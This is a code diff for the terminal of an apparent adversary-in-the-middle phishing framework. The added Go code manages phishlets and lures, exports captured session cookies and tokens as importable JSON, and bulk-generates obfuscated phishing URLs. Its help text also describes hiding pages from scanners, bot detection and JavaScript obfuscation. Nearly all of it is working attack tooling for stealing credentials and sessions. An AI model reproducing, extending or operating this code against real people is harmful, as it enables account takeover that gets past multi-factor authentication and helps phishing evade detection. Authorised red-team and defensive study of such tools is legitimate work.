@@ -1145,4 +1145,692 @@ func (t *Terminal) handleLures(args []string) error {
 
 			var s_paused string = higreen.Sprint(GetDurationString(time.Now(), time.Unix(l.PausedUntil, 0)))
 
-			keys := []string{"phishlet", "hostname", "path", "redirector", "ua_filter", "redirect_url", "paused", "info", "og_title", "og_desc
+			keys := []string{"phishlet", "hostname", "path", "redirector", "ua_filter", "redirect_url", "paused", "info", "og_title", "og_desc", "og_image", "og_url"}
+			vals := []string{hiblue.Sprint(l.Phishlet), cyan.Sprint(l.Hostname), hcyan.Sprint(l.Path), white.Sprint(l.Redirector), green.Sprint(l.UserAgentFilter), yellow.Sprint(l.RedirectUrl), s_paused, l.Info, dgray.Sprint(l.OgTitle), dgray.Sprint(l.OgDescription), dgray.Sprint(l.OgImageUrl), dgray.Sprint(l.OgUrl)}
+			log.Printf("\n%s\n", AsRows(keys, vals))
+
+			return nil
+		}
+	}
+
+	return fmt.Errorf("invalid syntax: %s", args)
+}
+
+func (t *Terminal) monitorLurePause() {
+	var pausedLures map[string]int64
+	pausedLures = make(map[string]int64)
+
+	for {
+		t_cur := time.Now()
+
+		for n, l := range t.cfg.lures {
+			if l.PausedUntil > 0 {
+				l_id := t.cfg.lureIds[n]
+				t_pause := time.Unix(l.PausedUntil, 0)
+				if t_pause.After(t_cur) {
+					pausedLures[l_id] = l.PausedUntil
+				} else {
+					if _, ok := pausedLures[l_id]; ok {
+						log.Info("[%s] lure (%d) is now active", l.Phishlet, n)
+					}
+					pausedLures[l_id] = 0
+					l.PausedUntil = 0
+				}
+			}
+		}
+
+		time.Sleep(500 * time.Millisecond)
+	}
+}
+
+func (t *Terminal) createHelp() {
+	h, _ := NewHelp()
+	h.AddCommand("config", "general", "manage general configuration", "Shows values of all configuration variables and allows to change them.", LAYER_TOP,
+		readline.PcItem("config", readline.PcItem("domain"), readline.PcItem("ipv4", readline.PcItem("external"), readline.PcItem("bind")), readline.PcItem("unauth_url"), readline.PcItem("autocert", readline.PcItem("on"), readline.PcItem("off")),
+			readline.PcItem("fingerprint", readline.PcItem("chrome"), readline.PcItem("firefox"), readline.PcItem("safari"), readline.PcItem("ios"), readline.PcItem("randomized"), readline.PcItem("off")),
+			readline.PcItem("rewrite_urls", readline.PcItem("true"), readline.PcItem("false")),
+			readline.PcItem("botguard", readline.PcItem("true"), readline.PcItem("false")),
+			readline.PcItem("obfuscation", readline.PcItem("javascript", readline.PcItem("off"), readline.PcItem("low"), readline.PcItem("medium"), readline.PcItem("high"), readline.PcItem("ultra")),
+				readline.PcItem("html", readline.PcItem("true"), readline.PcItem("false"))),
+			readline.PcItem("gophish", readline.PcItem("admin_url"), readline.PcItem("api_key"), readline.PcItem("insecure", readline.PcItem("true"), readline.PcItem("false")), readline.PcItem("test"))))
+	h.AddSubCommand("config", nil, "", "show all configuration variables")
+	h.AddSubCommand("config", []string{"domain"}, "domain <domain>", "set base domain for all phishlets (e.g. evilsite.com)")
+	h.AddSubCommand("config", []string{"ipv4"}, "ipv4 <ipv4_address>", "set ipv4 external address of the current server")
+	h.AddSubCommand("config", []string{"ipv4", "external"}, "ipv4 external <ipv4_address>", "set ipv4 external address of the current server")
+	h.AddSubCommand("config", []string{"ipv4", "bind"}, "ipv4 bind <ipv4_address>", "set ipv4 bind address of the current server")
+	h.AddSubCommand("config", []string{"unauth_url"}, "unauth_url <url>", "change the url where all unauthorized requests will be redirected to")
+	h.AddSubCommand("config", []string{"autocert"}, "autocert <on|off>", "enable or disable the automated certificate retrieval from letsencrypt")
+	h.AddSubCommand("config", []string{"fingerprint"}, "fingerprint <chrome|firefox|safari|ios|randomized|off>", "set outbound TLS fingerprint to impersonate a browser (enables http/2 upstream)")
+	h.AddSubCommand("config", []string{"rewrite_urls"}, "rewrite_urls <true|false>", "disguise phishing paths/query params in served HTML as /r/<token>")
+	h.AddSubCommand("config", []string{"botguard"}, "botguard <true|false>", "enable passive bot/scanner detection (flagged requests are served the spoofed website)")
+	h.AddSubCommand("config", []string{"obfuscation", "javascript"}, "obfuscation javascript <off|low|medium|high|ultra>", "obfuscate injected JavaScript with increasing strength")
+	h.AddSubCommand("config", []string{"obfuscation", "html"}, "obfuscation html <true|false>", "strip HTML comments and collapse inter-tag whitespace in proxied pages")
+	h.AddSubCommand("config", []string{"gophish", "admin_url"}, "gophish admin_url <url>", "set up the admin url of a gophish instance to communicate with (e.g. https://gophish.domain.com:7777)")
+	h.AddSubCommand("config", []string{"gophish", "api_key"}, "gophish api_key <key>", "set up the api key for the gophish instance to communicate with")
+	h.AddSubCommand("config", []string{"gophish", "insecure"}, "gophish insecure <true|false>", "enable or disable the verification of gophish tls certificate (set to `true` if using self-signed certificate)")
+	h.AddSubCommand("config", []string{"gophish", "test"}, "gophish test", "test the gophish configuration")
+
+	h.AddCommand("proxy", "general", "manage proxy configuration", "Configures proxy which will be used to proxy the connection to remote website", LAYER_TOP,
+		readline.PcItem("proxy", readline.PcItem("enable"), readline.PcItem("disable"), readline.PcItem("type"), readline.PcItem("address"), readline.PcItem("port"), readline.PcItem("username"), readline.PcItem("password")))
+	h.AddSubCommand("proxy", nil, "", "show all configuration variables")
+	h.AddSubCommand("proxy", []string{"enable"}, "enable", "enable proxy")
+	h.AddSubCommand("proxy", []string{"disable"}, "disable", "disable proxy")
+	h.AddSubCommand("proxy", []string{"type"}, "type <type>", "set proxy type: http (default), https, socks5, socks5h")
+	h.AddSubCommand("proxy", []string{"address"}, "address <address>", "set proxy address")
+	h.AddSubCommand("proxy", []string{"port"}, "port <port>", "set proxy port")
+	h.AddSubCommand("proxy", []string{"username"}, "username <username>", "set proxy authentication username")
+	h.AddSubCommand("proxy", []string{"password"}, "password <password>", "set proxy authentication password")
+
+	h.AddCommand("phishlets", "general", "manage phishlets configuration", "Shows status of all available phishlets and allows to change their parameters and enabled status.", LAYER_TOP,
+		readline.PcItem("phishlets", readline.PcItem("create", readline.PcItemDynamic(t.phishletPrefixCompleter)), readline.PcItem("delete", readline.PcItemDynamic(t.phishletPrefixCompleter)),
+			readline.PcItem("hostname", readline.PcItemDynamic(t.phishletPrefixCompleter)), readline.PcItem("enable", readline.PcItemDynamic(t.phishletPrefixCompleter)),
+			readline.PcItem("disable", readline.PcItemDynamic(t.phishletPrefixCompleter)), readline.PcItem("hide", readline.PcItemDynamic(t.phishletPrefixCompleter)),
+			readline.PcItem("unhide", readline.PcItemDynamic(t.phishletPrefixCompleter)), readline.PcItem("get-hosts", readline.PcItemDynamic(t.phishletPrefixCompleter)),
+			readline.PcItem("unauth_url", readline.PcItemDynamic(t.phishletPrefixCompleter))))
+	h.AddSubCommand("phishlets", nil, "", "show status of all available phishlets")
+	h.AddSubCommand("phishlets", nil, "<phishlet>", "show details of a specific phishlets")
+	h.AddSubCommand("phishlets", []string{"create"}, "create <phishlet> <child_name> <key1=value1> <key2=value2>", "create child phishlet from a template phishlet with custom parameters")
+	h.AddSubCommand("phishlets", []string{"delete"}, "delete <phishlet>", "delete child phishlet")
+	h.AddSubCommand("phishlets", []string{"hostname"}, "hostname <phishlet> <hostname>", "set hostname for given phishlet (e.g. this.is.not.a.phishing.site.evilsite.com)")
+	h.AddSubCommand("phishlets", []string{"unauth_url"}, "unauth_url <phishlet> <url>", "override global unauth_url just for this phishlet")
+	h.AddSubCommand("phishlets", []string{"enable"}, "enable <phishlet>", "enables phishlet and requests ssl/tls certificate if needed")
+	h.AddSubCommand("phishlets", []string{"disable"}, "disable <phishlet>", "disables phishlet")
+	h.AddSubCommand("phishlets", []string{"hide"}, "hide <phishlet>", "hides the phishing page, logging and redirecting all requests to it (good for avoiding scanners when sending out phishing links)")
+	h.AddSubCommand("phishlets", []string{"unhide"}, "unhide <phishlet>", "makes the phishing page available and reachable from the outside")
+	h.AddSubCommand("phishlets", []string{"get-hosts"}, "get-hosts <phishlet>", "generates entries for hosts file in order to use localhost for testing")
+
+	h.AddCommand("sessions", "general", "manage sessions and captured tokens with credentials", "Shows all captured credentials and authentication tokens. Allows to view full history of visits and delete logged sessions.", LAYER_TOP,
+		readline.PcItem("sessions", readline.PcItem("delete", readline.PcItem("all"))))
+	h.AddSubCommand("sessions", nil, "", "show history of all logged visits and captured credentials")
+	h.AddSubCommand("sessions", nil, "<id>", "show session details, including captured authentication tokens, if available")
+	h.AddSubCommand("sessions", []string{"delete"}, "delete <id>", "delete logged session with <id> (ranges with separators are allowed e.g. 1-7,10-12,15-25)")
+	h.AddSubCommand("sessions", []string{"delete", "all"}, "delete all", "delete all logged sessions")
+
+	h.AddCommand("lures", "general", "manage lures for generation of phishing urls", "Shows all create lures and allows to edit or delete them.", LAYER_TOP,
+		readline.PcItem("lures", readline.PcItem("create", readline.PcItemDynamic(t.phishletPrefixCompleter)), readline.PcItem("get-url"), readline.PcItem("pause"), readline.PcItem("unpause"),
+			readline.PcItem("edit", readline.PcItemDynamic(t.luresIdPrefixCompleter, readline.PcItem("hostname"), readline.PcItem("path"), readline.PcItem("redirect_url"), readline.PcItem("phishlet"), readline.PcItem("info"), readline.PcItem("og_title"), readline.PcItem("og_desc"), readline.PcItem("og_image"), readline.PcItem("og_url"), readline.PcItem("params"), readline.PcItem("ua_filter"), readline.PcItem("redirector", readline.PcItemDynamic(t.redirectorsPrefixCompleter)))),
+			readline.PcItem("delete", readline.PcItem("all"))))
+
+	h.AddSubCommand("lures", nil, "", "show all create lures")
+	h.AddSubCommand("lures", nil, "<id>", "show details of a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"create"}, "create <phishlet>", "creates new lure for given <phishlet>")
+	h.AddSubCommand("lures", []string{"delete"}, "delete <id>", "deletes lure with given <id>")
+	h.AddSubCommand("lures", []string{"delete", "all"}, "delete all", "deletes all created lures")
+	h.AddSubCommand("lures", []string{"get-url"}, "get-url <id> <key1=value1> <key2=value2>", "generates a phishing url for a lure with a given <id>, with optional parameters")
+	h.AddSubCommand("lures", []string{"get-url"}, "get-url <id> import <params_file> export <urls_file> <text|csv|json>", "generates phishing urls, importing parameters from <import_path> file and exporting them to <export_path>")
+	h.AddSubCommand("lures", []string{"pause"}, "pause <id> <1d2h3m4s>", "pause lure <id> for specific amount of time and redirect visitors to `unauth_url`")
+	h.AddSubCommand("lures", []string{"unpause"}, "unpause <id>", "unpause lure <id> and make it available again")
+	h.AddSubCommand("lures", []string{"edit", "hostname"}, "edit <id> hostname <hostname>", "sets custom phishing <hostname> for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "path"}, "edit <id> path <path>", "sets custom url <path> for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "redirector"}, "edit <id> redirector <path>", "sets an html redirector directory <path> for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "ua_filter"}, "edit <id> ua_filter <regexp>", "sets a regular expression user-agent whitelist filter <regexp> for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "redirect_url"}, "edit <id> redirect_url <redirect_url>", "sets redirect url that user will be navigated to on successful authorization, for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "phishlet"}, "edit <id> phishlet <phishlet>", "change the phishlet, the lure with a given <id> applies to")
+	h.AddSubCommand("lures", []string{"edit", "info"}, "edit <id> info <info>", "set personal information to describe a lure with a given <id> (display only)")
+	h.AddSubCommand("lures", []string{"edit", "og_title"}, "edit <id> og_title <title>", "sets opengraph title that will be shown in link preview, for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "og_desc"}, "edit <id> og_des <title>", "sets opengraph description that will be shown in link preview, for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "og_image"}, "edit <id> og_image <title>", "sets opengraph image url that will be shown in link preview, for a lure with a given <id>")
+	h.AddSubCommand("lures", []string{"edit", "og_url"}, "edit <id> og_url <title>", "sets opengraph url that will be shown in link preview, for a lure with a given <id>")
+
+	h.AddCommand("blacklist", "general", "manage automatic blacklisting of requesting ip addresses", "Select what kind of requests should result in requesting IP addresses to be blacklisted.", LAYER_TOP,
+		readline.PcItem("blacklist", readline.PcItem("all"), readline.PcItem("unauth"), readline.PcItem("noadd"), readline.PcItem("off"), readline.PcItem("log", readline.PcItem("on"), readline.PcItem("off"))))
+
+	h.AddSubCommand("blacklist", nil, "", "show current blacklisting mode")
+	h.AddSubCommand("blacklist", []string{"all"}, "all", "block and blacklist ip addresses for every single request (even authorized ones!)")
+	h.AddSubCommand("blacklist", []string{"unauth"}, "unauth", "block and blacklist ip addresses only for unauthorized requests")
+	h.AddSubCommand("blacklist", []string{"noadd"}, "noadd", "block but do not add new ip addresses to blacklist")
+	h.AddSubCommand("blacklist", []string{"off"}, "off", "ignore blacklist and allow every request to go through")
+	h.AddSubCommand("blacklist", []string{"log"}, "log <on|off>", "enable or disable log output for blacklist messages")
+
+	h.AddCommand("test-certs", "general", "test TLS certificates for active phishlets", "Test availability of set up TLS certificates for active phishlets.", LAYER_TOP,
+		readline.PcItem("test-certs"))
+
+	h.AddCommand("clear", "general", "clears the screen", "Clears the screen.", LAYER_TOP,
+		readline.PcItem("clear"))
+
+	t.hlp = h
+}
+
+func (t *Terminal) cookieTokensToJSON(tokens map[string]map[string]*database.CookieToken) string {
+	type Cookie struct {
+		Path           string `json:"path"`
+		Domain         string `json:"domain"`
+		ExpirationDate int64  `json:"expirationDate"`
+		Value          string `json:"value"`
+		Name           string `json:"name"`
+		HttpOnly       bool   `json:"httpOnly"`
+		HostOnly       bool   `json:"hostOnly"`
+		Secure         bool   `json:"secure"`
+		Session        bool   `json:"session"`
+	}
+
+	var cookies []*Cookie
+	for domain, tmap := range tokens {
+		for k, v := range tmap {
+			c := &Cookie{
+				Path:           v.Path,
+				Domain:         domain,
+				ExpirationDate: time.Now().Add(365 * 24 * time.Hour).Unix(),
+				Value:          v.Value,
+				Name:           k,
+				HttpOnly:       v.HttpOnly,
+				Secure:         false,
+				Session:        false,
+			}
+			if strings.Index(k, "__Host-") == 0 || strings.Index(k, "__Secure-") == 0 {
+				c.Secure = true
+			}
+			if domain[:1] == "." {
+				c.HostOnly = false
+				// c.Domain = domain[1:] - bug support no longer needed
+				// NOTE: EditThisCookie was phased out in Chrome as it did not upgrade to manifest v3. The extension had a bug that I had to support to make the exported cookies work for !hostonly cookies.
+				// Use StorageAce extension from now on: https://chromewebstore.google.com/detail/storageace/cpbgcbmddckpmhfbdckeolkkhkjjmplo
+			} else {
+				c.HostOnly = true
+			}
+			if c.Path == "" {
+				c.Path = "/"
+			}
+			cookies = append(cookies, c)
+		}
+	}
+
+	json, _ := json.Marshal(cookies)
+	return string(json)
+}
+
+func (t *Terminal) tokensToJSON(tokens map[string]string) string {
+	var ret string
+	white := color.New(color.FgHiWhite)
+	for k, v := range tokens {
+		ret += fmt.Sprintf("%s: %s\n", k, white.Sprint(v))
+	}
+	return ret
+}
+
+func (t *Terminal) checkStatus() {
+	if t.cfg.GetBaseDomain() == "" {
+		log.Warning("server domain not set! type: config domain <domain>")
+	}
+	if t.cfg.GetServerExternalIP() == "" {
+		log.Warning("server external ip not set! type: config ipv4 external <external_ipv4_address>")
+	}
+}
+
+func (t *Terminal) manageCertificates(verbose bool) {
+	if !t.p.developer {
+		if t.cfg.IsAutocertEnabled() {
+			hosts := t.p.cfg.GetActiveHostnames("")
+			//wc_host := t.p.cfg.GetWildcardHostname()
+			//hosts := []string{wc_host}
+			//hosts = append(hosts, t.p.cfg.GetActiveHostnames("")...)
+			if verbose {
+				log.Info("obtaining and setting up %d TLS certificates - please wait up to 60 seconds...", len(hosts))
+			}
+			err := t.p.crt_db.setManagedSync(hosts, 60*time.Second)
+			if err != nil {
+				log.Error("failed to set up TLS certificates: %s", err)
+				log.Error("run 'test-certs' command to retry")
+				return
+			}
+			if verbose {
+				log.Info("successfully set up all TLS certificates")
+			}
+		} else {
+			err := t.p.crt_db.setUnmanagedSync(verbose)
+			if err != nil {
+				log.Error("failed to set up TLS certificates: %s", err)
+				log.Error("run 'test-certs' command to retry")
+				return
+			}
+		}
+	}
+}
+
+func (t *Terminal) sprintPhishletStatus(site string) string {
+	higreen := color.New(color.FgHiGreen)
+	logreen := color.New(color.FgGreen)
+	hiblue := color.New(color.FgHiBlue)
+	blue := color.New(color.FgBlue)
+	cyan := color.New(color.FgHiCyan)
+	yellow := color.New(color.FgYellow)
+	higray := color.New(color.FgWhite)
+	logray := color.New(color.FgHiBlack)
+	n := 0
+	cols := []string{"phishlet", "status", "visibility", "hostname", "unauth_url"}
+	var rows [][]string
+
+	var pnames []string
+	for s := range t.cfg.phishlets {
+		pnames = append(pnames, s)
+	}
+	sort.Strings(pnames)
+
+	for _, s := range pnames {
+		pl := t.cfg.phishlets[s]
+		if site == "" || s == site {
+			_, err := t.cfg.GetPhishlet(s)
+			if err != nil {
+				continue
+			}
+
+			status := logray.Sprint("disabled")
+			if pl.isTemplate {
+				status = yellow.Sprint("template")
+			} else if t.cfg.IsSiteEnabled(s) {
+				status = higreen.Sprint("enabled")
+			}
+			hidden_status := higray.Sprint("visible")
+			if t.cfg.IsSiteHidden(s) {
+				hidden_status = logray.Sprint("hidden")
+			}
+			domain, _ := t.cfg.GetSiteDomain(s)
+			unauth_url, _ := t.cfg.GetSiteUnauthUrl(s)
+			n += 1
+
+			if s == site {
+				var param_names string
+				for k, v := range pl.customParams {
+					if len(param_names) > 0 {
+						param_names += "; "
+					}
+					param_names += k
+					if v != "" {
+						param_names += ": " + v
+					}
+				}
+
+				keys := []string{"phishlet", "parent", "status", "visibility", "hostname", "unauth_url", "params"}
+				vals := []string{hiblue.Sprint(s), blue.Sprint(pl.ParentName), status, hidden_status, cyan.Sprint(domain), logreen.Sprint(unauth_url), logray.Sprint(param_names)}
+				return AsRows(keys, vals)
+			} else if site == "" {
+				rows = append(rows, []string{hiblue.Sprint(s), status, hidden_status, cyan.Sprint(domain), logreen.Sprint(unauth_url)})
+			}
+		}
+	}
+	return AsTable(cols, rows)
+}
+
+func (t *Terminal) sprintIsEnabled(enabled bool) string {
+	logray := color.New(color.FgHiBlack)
+	normal := color.New(color.Reset)
+
+	if enabled {
+		return normal.Sprint("true")
+	} else {
+		return logray.Sprint("false")
+	}
+}
+
+func (t *Terminal) sprintLures() string {
+	higreen := color.New(color.FgHiGreen)
+	hiblue := color.New(color.FgHiBlue)
+	yellow := color.New(color.FgYellow)
+	cyan := color.New(color.FgCyan)
+	hcyan := color.New(color.FgHiCyan)
+	white := color.New(color.FgHiWhite)
+	//n := 0
+	cols := []string{"id", "phishlet", "hostname", "path", "redirector", "redirect_url", "paused", "og"}
+	var rows [][]string
+	for n, l := range t.cfg.lures {
+		var og string
+		if l.OgTitle != "" {
+			og += higreen.Sprint("x")
+		} else {
+			og += "-"
+		}
+		if l.OgDescription != "" {
+			og += higreen.Sprint("x")
+		} else {
+			og += "-"
+		}
+		if l.OgImageUrl != "" {
+			og += higreen.Sprint("x")
+		} else {
+			og += "-"
+		}
+		if l.OgUrl != "" {
+			og += higreen.Sprint("x")
+		} else {
+			og += "-"
+		}
+
+		var s_paused string = higreen.Sprint(GetDurationString(time.Now(), time.Unix(l.PausedUntil, 0)))
+
+		rows = append(rows, []string{strconv.Itoa(n), hiblue.Sprint(l.Phishlet), cyan.Sprint(l.Hostname), hcyan.Sprint(l.Path), white.Sprint(l.Redirector), yellow.Sprint(l.RedirectUrl), s_paused, og})
+	}
+	return AsTable(cols, rows)
+}
+
+func (t *Terminal) phishletPrefixCompleter(args string) []string {
+	return t.cfg.GetPhishletNames()
+}
+
+func (t *Terminal) redirectorsPrefixCompleter(args string) []string {
+	dir := t.cfg.GetRedirectorsDir()
+
+	files, err := ioutil.ReadDir(dir)
+	if err != nil {
+		return []string{}
+	}
+	var ret []string
+	for _, f := range files {
+		if f.IsDir() {
+			index_path1 := filepath.Join(dir, f.Name(), "index.html")
+			index_path2 := filepath.Join(dir, f.Name(), "index.htm")
+			index_found := ""
+			if _, err := os.Stat(index_path1); !os.IsNotExist(err) {
+				index_found = index_path1
+			} else if _, err := os.Stat(index_path2); !os.IsNotExist(err) {
+				index_found = index_path2
+			}
+			if index_found != "" {
+				name := f.Name()
+				if strings.Contains(name, " ") {
+					name = "\"" + name + "\""
+				}
+				ret = append(ret, name)
+			}
+		}
+	}
+	return ret
+}
+
+func (t *Terminal) luresIdPrefixCompleter(args string) []string {
+	var ret []string
+	for n := range t.cfg.lures {
+		ret = append(ret, strconv.Itoa(n))
+	}
+	return ret
+}
+
+func (t *Terminal) importParamsFromFile(base_url string, path string) ([]string, []map[string]string, error) {
+	var ret []string
+	var ret_params []map[string]string
+
+	f, err := os.OpenFile(path, os.O_RDONLY, 0644)
+	if err != nil {
+		return ret, ret_params, err
+	}
+	defer f.Close()
+
+	var format string = "text"
+	if filepath.Ext(path) == ".csv" {
+		format = "csv"
+	} else if filepath.Ext(path) == ".json" {
+		format = "json"
+	}
+
+	log.Info("importing parameters file as: %s", format)
+
+	switch format {
+	case "text":
+		fs := bufio.NewScanner(f)
+		fs.Split(bufio.ScanLines)
+
+		n := 0
+		for fs.Scan() {
+			n += 1
+			l := fs.Text()
+			// remove comments
+			if n := strings.Index(l, ";"); n > -1 {
+				l = l[:n]
+			}
+			l = strings.Trim(l, " ")
+
+			if len(l) > 0 {
+				args, err := parser.Parse(l)
+				if err != nil {
+					log.Error("syntax error at line %d: [%s] %v", n, l, err)
+					continue
+				}
+
+				params := url.Values{}
+				map_params := make(map[string]string)
+				for _, val := range args {
+					sp := strings.Index(val, "=")
+					if sp == -1 {
+						log.Error("invalid parameter syntax at line %d: [%s]", n, val)
+						continue
+					}
+					k := val[:sp]
+					v := val[sp+1:]
+
+					params.Add(k, v)
+					map_params[k] = v
+				}
+
+				if len(params) > 0 {
+					ret = append(ret, t.createPhishUrl(base_url, &params))
+					ret_params = append(ret_params, map_params)
+				}
+			}
+		}
+	case "csv":
+		r := csv.NewReader(bufio.NewReader(f))
+
+		param_names, err := r.Read()
+		if err != nil {
+			return ret, ret_params, err
+		}
+
+		var params []string
+		for params, err = r.Read(); err == nil; params, err = r.Read() {
+			if len(params) != len(param_names) {
+				log.Error("number of csv values do not match number of keys: %v", params)
+				continue
+			}
+
+			item := url.Values{}
+			map_params := make(map[string]string)
+			for n, param := range params {
+				item.Add(param_names[n], param)
+				map_params[param_names[n]] = param
+			}
+			if len(item) > 0 {
+				ret = append(ret, t.createPhishUrl(base_url, &item))
+				ret_params = append(ret_params, map_params)
+			}
+		}
+		if err != io.EOF {
+			return ret, ret_params, err
+		}
+	case "json":
+		data, err := ioutil.ReadAll(bufio.NewReader(f))
+		if err != nil {
+			return ret, ret_params, err
+		}
+
+		var params_json []map[string]interface{}
+
+		err = json.Unmarshal(data, &params_json)
+		if err != nil {
+			return ret, ret_params, err
+		}
+
+		for _, json_params := range params_json {
+			item := url.Values{}
+			map_params := make(map[string]string)
+			for k, v := range json_params {
+				if val, ok := v.(string); ok {
+					item.Add(k, val)
+					map_params[k] = val
+				} else {
+					log.Error("json parameter '%s' value must be of type string", k)
+				}
+			}
+			if len(item) > 0 {
+				ret = append(ret, t.createPhishUrl(base_url, &item))
+				ret_params = append(ret_params, map_params)
+			}
+		}
+
+		/*
+			r := json.NewDecoder(bufio.NewReader(f))
+
+			t, err := r.Token()
+			if err != nil {
+				return ret, ret_params, err
+			}
+			if s, ok := t.(string); ok && s == "[" {
+				for r.More() {
+					t, err := r.Token()
+					if err != nil {
+						return ret, ret_params, err
+					}
+
+					if s, ok := t.(string); ok && s == "{" {
+						for r.More() {
+							t, err := r.Token()
+							if err != nil {
+								return ret, ret_params, err
+							}
+
+
+						}
+					}
+				}
+			} else {
+				return ret, ret_params, fmt.Errorf("array of parameters not found")
+			}*/
+	}
+	return ret, ret_params, nil
+}
+
+func (t *Terminal) exportPhishUrls(export_path string, phish_urls []string, phish_params []map[string]string, format string) error {
+	if len(phish_urls) != len(phish_params) {
+		return fmt.Errorf("phishing urls and phishing parameters count do not match")
+	}
+	if !stringExists(format, []string{"text", "csv", "json"}) {
+		return fmt.Errorf("export format can only be 'text', 'csv' or 'json'")
+	}
+
+	f, err := os.OpenFile(export_path, os.O_CREATE|os.O_WRONLY|os.O_TRUNC, 0644)
+	if err != nil {
+		return err
+	}
+	defer f.Close()
+
+	if format == "text" {
+		for n, phish_url := range phish_urls {
+			var params string
+			m := 0
+			params_row := phish_params[n]
+			for k, v := range params_row {
+				if m > 0 {
+					params += " "
+				}
+				params += fmt.Sprintf("%s=\"%s\"", k, v)
+				m += 1
+			}
+
+			_, err := f.WriteString(phish_url + " ; " + params + "\n")
+			if err != nil {
+				return err
+			}
+		}
+	} else if format == "csv" {
+		var data [][]string
+
+		w := csv.NewWriter(bufio.NewWriter(f))
+
+		var cols []string
+		var param_names []string
+		cols = append(cols, "url")
+		for _, params_row := range phish_params {
+			for k := range params_row {
+				if !stringExists(k, param_names) {
+					cols = append(cols, k)
+					param_names = append(param_names, k)
+				}
+			}
+		}
+		data = append(data, cols)
+
+		for n, phish_url := range phish_urls {
+			params := phish_params[n]
+
+			var vals []string
+			vals = append(vals, phish_url)
+
+			for _, k := range param_names {
+				vals = append(vals, params[k])
+			}
+
+			data = append(data, vals)
+		}
+
+		err := w.WriteAll(data)
+		if err != nil {
+			return err
+		}
+	} else if format == "json" {
+		type UrlItem struct {
+			PhishUrl string            `json:"url"`
+			Params   map[string]string `json:"params"`
+		}
+
+		var items []UrlItem
+
+		for n, phish_url := range phish_urls {
+			params := phish_params[n]
+
+			item := UrlItem{
+				PhishUrl: phish_url,
+				Params:   params,
+			}
+
+			items = append(items, item)
+		}
+
+		data, err := json.MarshalIndent(items, "", "\t")
+		if err != nil {
+			return err
+		}
+
+		_, err = f.WriteString(string(data))
+		if err != nil {
+			return err
+		}
+	}
+
+	return nil
+}
+
+func (t *Terminal) createPhishUrl(base_url string, params *url.Values) string {
+	var ret string = base_url
+	if len(*params) > 0 {
+		key_arg := strings.ToLower(GenRandomString(rand.Intn(3) + 1))
+
+		enc_key := GenRandomAlphanumString(8)
+		dec_params := params.Encode()
+
+		var crc byte
+		for _, c := range dec_params {
+			crc += byte(c)
+		}
+
+		c, _ := rc4.NewCipher([]byte(enc_key))
+		enc_params := make([]byte, len(dec_params)+1)
+		c.XORKeyStream(enc_params[1:], []byte(dec_params))
+		enc_params[0] = crc
+
+		key_val := enc_key + base64.RawURLEncoding.EncodeToString([]byte(enc_params))
+		ret += "?" + key_arg + "=" + key_val
+	}
+	return ret
+}
+
+func (t *Terminal) sprintVar(k string, v string) string {
+	vc := color.New(color.FgYellow)
+	return k + ": " + vc.Sprint(v)
+}
+
+func (t *Terminal) filterInput(r rune) (rune, bool) {
+	switch r {
+	// block CtrlZ feature
+	case readline.CharCtrlZ:
+		return r, false
+	}
+	return r, true
+}
